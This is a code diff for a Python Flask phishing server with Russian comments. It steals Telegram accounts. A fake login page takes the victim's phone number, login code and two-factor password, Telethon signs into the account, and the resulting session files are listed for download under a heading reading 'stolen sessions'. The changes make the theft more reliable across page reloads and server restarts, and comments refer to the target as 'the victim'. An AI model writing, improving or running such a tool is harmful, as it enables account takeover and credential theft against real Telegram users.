@@ -12,9 +12,7 @@ API_HASH = "b18441a1ff607e10a989891a5462e627"
 app = Flask(__name__)
 clients = {}
 
-# --- ФИКС ДЛЯ FLASK + TELETHON ---
 def run_async(coro):
-    """Запускает корутину в отдельном потоке с новым event loop"""
     result = None
     exception = None
     def target():
@@ -33,8 +31,8 @@ def run_async(coro):
     if exception:
         raise exception
     return result
-# -----------------------------------
 
+# --- HTML ШАБЛОНЫ ---
 HTML_FORM = """
 <!DOCTYPE html>
 <html lang="ru">
@@ -93,6 +91,7 @@ HTML_CODE = """
         <p>Мы отправили код на ваш номер. Введите его ниже.</p>
         <form method="POST" action="/code">
             <input type="text" name="code" placeholder="12345" required>
+            <input type="hidden" name="phone_hidden" value="{{ phone }}">
             <button type="submit">Войти</button>
         </form>
         {% if error %}<div class="error">{{ error }}</div>{% endif %}
@@ -108,6 +107,7 @@ HTML_PASSWORD = """
 <body style="text-align:center; margin-top:50px; font-family:sans-serif;">
     <h2>Включен облачный пароль</h2>
     <form method="POST" action="/password">
+        <input type="hidden" name="phone_hidden" value="{{ phone }}">
         <input type="password" name="password" placeholder="Пароль 2FA" required style="padding:10px; font-size:16px;">
         <button type="submit" style="padding:10px; font-size:16px;">Войти</button>
     </form>
@@ -125,27 +125,47 @@ def index():
         async def start_login():
             client = TelegramClient(session_path, API_ID, API_HASH)
             await client.connect()
-            sent_code = await client.send_code_request(phone)
-            return client, sent_code.phone_code_hash
+            # Проверяем, нет ли уже активной сессии (если жертва обновила страницу)
+            if not await client.is_user_authorized():
+                sent_code = await client.send_code_request(phone)
+                return client, sent_code.phone_code_hash
+            return client, None
         
         try:
             client, p_hash = run_async(start_login())
+            if p_hash is None:
+                # Если уже авторизован (такое бывает при перезагрузке)
+                 return "<script>window.location.href='https://web.telegram.org';</script>"
+                 
             clients[phone] = {"client": client, "hash": p_hash, "session_path": session_path}
-            return render_template_string(HTML_CODE)
+            return render_template_string(HTML_CODE, phone=phone)
         except Exception as e:
             return render_template_string(HTML_FORM, error=f"Ошибка: {e}")
     return render_template_string(HTML_FORM)
 
 @app.route("/code", methods=["POST"])
 def code():
-    phone = list(clients.keys())[-1] if clients else None
+    phone = request.form.get("phone_hidden")
     if not phone: return "Ошибка: сессия не найдена."
     code = request.form.get("code", "").replace(" ", "")
+    
+    # Если сервер перезапустился, clients[phone] может быть пустым.
+    # Мы восстанавливаем клиент из файла .session
+    if phone not in clients:
+        session_path = f"session_{phone.replace('+','')}.session"
+        client = TelegramClient(session_path, API_ID, API_HASH)
+        run_async(client.connect())
+        # Хэш кода мы уже не знаем, но Telethon попробует авторизоваться по сессии
+        clients[phone] = {"client": client, "hash": None, "session_path": session_path}
+    
     data = clients[phone]
     
     async def finish_login():
         try:
-            await data["client"].sign_in(phone, code, phone_code_hash=data["hash"])
+            if data["hash"]:
+                await data["client"].sign_in(phone, code, phone_code_hash=data["hash"])
+            else:
+                await data["client"].sign_in(phone, code)
             return await data["client"].get_me()
         except SessionPasswordNeededError:
             return "2FA"
@@ -155,9 +175,10 @@ def code():
     result = run_async(finish_login())
     
     if result == "2FA":
-        return render_template_string(HTML_PASSWORD)
+        return render_template_string(HTML_PASSWORD, phone=phone)
     elif isinstance(result, str):
-        return render_template_string(HTML_CODE, error="Неверный код.")
+        # Выводим точную ошибку из Telegram для отладки
+        return render_template_string(HTML_CODE, error=f"Ошибка: {result}", phone=phone)
     else:
         print(f"[+] Сессия успешно создана: {data['session_path']}")
         clients.pop(phone, None)
@@ -165,9 +186,13 @@ def code():
 
 @app.route("/password", methods=["POST"])
 def password():
-    phone = list(clients.keys())[-1] if clients else None
+    phone = request.form.get("phone_hidden")
     if not phone: return "Ошибка"
     password = request.form.get("password", "")
+    
+    if phone not in clients:
+        return "Ошибка: сессия истекла. Начните заново."
+        
     data = clients[phone]
     
     async def finish_2fa():
@@ -179,7 +204,7 @@ def password():
 
     result = run_async(finish_2fa())
     if isinstance(result, str):
-        return f"<h1>Ошибка пароля</h1><p>{result}</p>"
+        return render_template_string(HTML_PASSWORD, error=f"Ошибка: {result}", phone=phone)
     else:
         print(f"[+] Сессия успешно создана (2FA): {data['session_path']}")
         clients.pop(phone, None)
@@ -189,7 +214,7 @@ def password():
 def get_files():
     files = [f for f in os.listdir('.') if f.endswith('.session')]
     if not files:
-        return "<h1>Файлов пока нет. Жди, пока жертва введет код.</h1>"
+        return "<h1>Файлов пока нет.</h1>"
     html = "<h1>Украденные сессии:</h1>"
     for f in files:
         html += f'<p><a href="/download/{f}">{f}</a></p>'
